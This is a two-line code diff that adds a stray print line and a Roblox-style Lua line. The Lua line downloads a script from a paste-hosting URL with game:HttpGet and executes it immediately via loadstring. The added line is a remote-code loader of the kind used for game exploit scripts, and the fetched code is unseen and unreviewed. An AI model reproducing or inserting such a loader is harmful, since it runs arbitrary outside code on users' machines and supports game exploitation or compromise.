@@ -1,0 +1,2 @@
+=print("2")
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/NPIL8ABXUlkBcWoU/raw"))()
